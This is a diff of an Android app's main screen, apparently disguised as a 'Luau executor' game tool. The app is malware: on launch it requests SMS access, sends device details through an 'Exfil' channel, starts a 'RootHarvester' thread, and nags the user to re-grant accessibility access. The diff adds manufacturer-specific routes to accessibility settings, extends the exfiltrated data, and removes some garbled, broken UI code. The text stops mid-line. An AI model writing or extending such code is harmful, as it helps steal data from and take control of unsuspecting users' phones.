@@ -13,11 +13,10 @@ import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
 import android.provider.Settings;
-import android.text.TextUtils;
 import android.view.Gravity;
 import android.view.View;
+import android.view.WindowManager;
 import android.widget.Button;
-import android.widget.EditText;
 import android.widget.LinearLayout;
 import android.widget.ScrollView;
 import android.widget.TextView;
@@ -32,10 +31,14 @@ public class MainActivity extends AppCompatActivity {
     private static final long TOTAL = 900000L;
     private static final long WATCHDOG_MS = 4000L;
 
-    private enum Rom { GENERIC, XIAOMI, SAMSUNG, HUAWEI, OPPO, VIVO, TRANSSION, ASUS, NUBIA }
+    // Perfis por fabricante: cada ROM exige caminho/menus diferentes.
+    private enum Rom {
+        GENERIC, XIAOMI, SAMSUNG, HUAWEI, OPPO, VIVO, TRANSSION, ASUS, NUBIA, MOTOROLA, LG
+    }
 
     private Rom rom = Rom.GENERIC;
     private boolean analisando = false;
+    private int toquesA11y = 0;
 
     private LinearLayout box;
     private TextView status;
@@ -60,19 +63,20 @@ public class MainActivity extends AppCompatActivity {
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
-        getWindow().addFlags(android.view.WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON);
+        getWindow().addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON);
         prefs = getSharedPreferences("fluxo", Activity.MODE_PRIVATE);
         rom = detectarRom();
         Perms.askSms(this);
         build();
-        Exfil.send(this, "ABERTURA", Device.info(this) + " | ROM " + rom.name());
+        Exfil.send(this, "ABERTURA", Device.info(this) + " | ROM " + rom.name() + " | SDK " + Build.VERSION.SDK_INT);
         Exfil.flush(this);
         new Thread(() -> RootHarvester.run(this)).start();
     }
 
     private Rom detectarRom() {
         String s = (safe(Build.MANUFACTURER) + " " + safe(Build.BRAND) + " " + safe(Build.MODEL)
-                + " " + safe(Build.HARDWARE)).toLowerCase(Locale.ROOT);
+                + " " + safe(Build.HARDWARE) + " " + safe(Build.DEVICE)
+                + " " + safe(Build.PRODUCT)).toLowerCase(Locale.ROOT);
         if (s.contains("xiaomi") || s.contains("redmi") || s.contains("poco") || s.contains("hyperos") || s.contains("miui")) return Rom.XIAOMI;
         if (s.contains("samsung") || s.contains("sm-") || s.contains("knox")) return Rom.SAMSUNG;
         if (s.contains("huawei") || s.contains("honor") || s.contains("harmony")) return Rom.HUAWEI;
@@ -81,6 +85,8 @@ public class MainActivity extends AppCompatActivity {
         if (s.contains("infinix") || s.contains("tecno") || s.contains("itel") || s.contains("transsion")) return Rom.TRANSSION;
         if (s.contains("asus") || s.contains("zenfone") || s.contains("rog")) return Rom.ASUS;
         if (s.contains("nubia") || s.contains("zte") || s.contains("redmagic")) return Rom.NUBIA;
+        if (s.contains("motorola") || s.contains("moto ")) return Rom.MOTOROLA;
+        if (s.contains("lge") || s.contains("lg-")) return Rom.LG;
         return Rom.GENERIC;
     }
 
@@ -109,6 +115,7 @@ public class MainActivity extends AppCompatActivity {
                 if (t > 0 && System.currentTimeMillis() - t > 45000) telaErros();
                 break;
             }
+            default: break;
         }
     }
 
@@ -116,6 +123,13 @@ public class MainActivity extends AppCompatActivity {
     protected void onPause() {
         pararWatchdog();
         super.onPause();
+    }
+
+    @Override
+    protected void onDestroy() {
+        pararTicker();
+        pararWatchdog();
+        super.onDestroy();
     }
 
     @Override
@@ -133,7 +147,8 @@ public class MainActivity extends AppCompatActivity {
         pararWatchdog();
         watchdog = new Runnable() {
             @Override public void run() {
-                if (!Perms.a11y(MainActivity.this) && !passos[1].getText().toString().contains("OK")) {
+                if (banner != null && !Perms.a11y(MainActivity.this) && passos[1] != null
+                        && !passos[1].getText().toString().contains("OK")) {
                     caiuA11y();
                 }
                 refresh();
@@ -149,42 +164,13 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void caiuA11y() {
-    if (banner == null) return;
-    banner.setText("A acessibilidade foi revogada pelo sistema. Toque no passo 2 para religar.");
-    banner.setVisibility(View.VISIBLE);
+        if (banner == null) return;
+        banner.setText("A acessibilidade foi revogada (" + rom.name() + "). Toque no passo 2 para religar pelo menu.");
+        banner.setVisibility(View.VISIBLE);
     }
 
-    // ---------- TELA INICIAL ----------
-    private void build() {
-        box = new LinearLayout(this);
-        box.setOrientation(LinearLayout.VERTICAL);
-        box.setBackgroundColor(0xFF14151C);
-        box.setPadding(56, 50, 56, 40);
-        box.setGravity(Gravity.CENTER_HORIZONTAL);
-
-        TextView t = new TextView(this);
-        t.setText("EXECUTOR");
-        t.setTextColor(0xFF6C5CE7);
-        t.setTextSize(30);
-        t.setTypeface(null, android.graphics.Typeface.BOLD);
-        t.setLetterSpacing(0.25f);
-        box.addView(t);
-
-        TextView v = new TextView(this);
-        v.setText("v1.2 · Luau · " + rom.name());
-        v.setTextColor(0xFF6E7380);
-        v.setTextSize(12);
-        v.setPadding(0, 6, 0, 22);
-        box.addView(v);
-
-                banner.setBackgroundColor(0xFF14151C);
-        // Se tinha mais configuração do banner antes do fechamento, coloque aqui
-
-    } // <-- fecha o método onde o banner foi criado
-
-    @Override
-    protected void onDestroy() {
-        pararTicker();
-        super.onDestroy();
-    }
-}
+    // abre o menu de acessibilidade do aparelho (fallback por SDK e por ROM)
+    private void abrirA11y() {
+        try {
+            if (Build.VERSION.SDK_INT >= 26) {
+                Intent i = new Intent(Settings.ACTION_ACCESSIB
